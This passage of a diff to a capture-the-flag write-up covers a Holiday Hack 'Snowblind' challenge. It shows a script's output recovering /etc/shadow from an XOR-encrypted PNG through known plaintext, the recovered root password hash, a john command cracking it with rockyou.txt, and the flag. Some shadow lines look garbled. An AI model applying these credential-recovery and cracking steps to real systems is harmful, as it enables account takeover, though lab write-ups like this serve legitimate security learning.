14%82%81%1C%E0%00%1D%A8%A0%8A%02%0E%F3%0DE%B4%E4%1E1%BC%C6%3C%8A%29%22%92%E7ld%0FWA%24%D3%03%86%91A%0F%22%A9%E7%29q%FCE%19h%A053%F8%8CX%A2%A8%A35sY%CA-%22%A8%E2%29%FBC%2C%A2%2BQ4%12%C1%C7%3C%60%13%87%A8%E5%01%EB%D9%C63NPK%0Ff%92%C5y%22%18%CF%04j%D9%15%C1%13%9Er%81J%3E%60%2B5%2C%A6%8C%16d%B1%88%7FU%8B%23%8ADvQ%CB%5C%EAi%E4%18sh%16p%93z%CAY%C8%A7M%F65%90%40%06%F3%09%91MG%92I%22%93%08.%F07%DD8%C8%BB%D4%F13%B6%F0%8C%E5%DC%F1%FF%F2%0F%A2ZV%85H%E8yh%00%00%00%00IEND%AEB%60%82root@ip-172-31-6-243:~#
 ```
 
-We should be able to reverse the process in backup.py and get shadow back, we have we created it which is nice.
+I did get the image to render.
 
-After 3 attempts I got this.
+<img width="293" height="315" alt="image" src="https://github.com/user-attachments/assets/4483cfb7-09d6-4b55-95ee-bbc7eccde1e0" />
+
+So pretty!
+
+We should be able to reverse the process that created it in backup.py and get shadow back, this would be harder without access to the code that created it.
+
+After 3 attempts I got this. 
+
+The `KNOWN_PLAINTEXT = b"root:$"` is a catch to try and see if we are doing it right.
 
 ```
 #!/usr/bin/env python3
@@ -3736,16 +3748,19 @@ if __name__ == "__main__":
 Ho Ho Ho, we are so close.
 
 ```
-./get.py
+./get.py 
 [*] Loading PNG from sec
 [*] Extracting encrypted data from PNG
 [*] Recovering XOR key
 [+] Key recovered: ccf2f2ad2ef9
 [*] Decrypting /etc/shadow
 [+] /etc/shadow recovered -> shadow.recovered
-user@user-VirtualBox:~/Desktop/Snowblind/gotroot$ ls
-file  get.py  sec  shadow.recovered
-user@user-VirtualBox:~/Desktop/Snowblind/gotroot$ cat shadow.recovered
+```
+
+We got our hash!
+
+```
+user@user-VirtualBox:~/Desktop/Snowblind/gotroot$ cat shadow.recovered 
 root:$5$cRqqIuQIhQBC5fDG$9fO47ntK6qxgZJJcvjteakPZ/Z6FiXwer5lxHrnBuC2:20392:0:99999:7:::
 daemon:*:20381:0:99999:7:::
 bin:*:20381:0:99999:7:::
@@ -3755,7 +3770,7 @@ sys:*:20E81:0:O9999:7:::
 
 ### John the ripper
 
-Just need to crack that hash.
+Just need to crack that hash. It is always rockyou.txt, I just guessed.
 
 `john --wordlist=rockyou.txt shadow`
 
@@ -3802,7 +3817,7 @@ Here is your secret key to plug in your badge and stop the plan:
 hhc25{Frostify_The_World_c05730b46d0f30c9d068343e9d036f80}
 ```
 
-### Victory
+### Glory
 
 <img width="505" height="299" alt="image" src="https://github.com/user-attachments/assets/9dbc6b49-f80b-4c80-9bbc-248e01db3ab5" />
 
@@ -3815,3 +3830,4 @@ We did it!
 <img width="1430" height="276" alt="image" src="https://github.com/user-attachments/assets/e70528cf-eeae-4013-9f8f-7e88df1c7dcb" />
 
 ![end](https://github.com/user-attachments/assets/8f3cc6d0-39f0-402c-8eed-a46b23b87426)
+
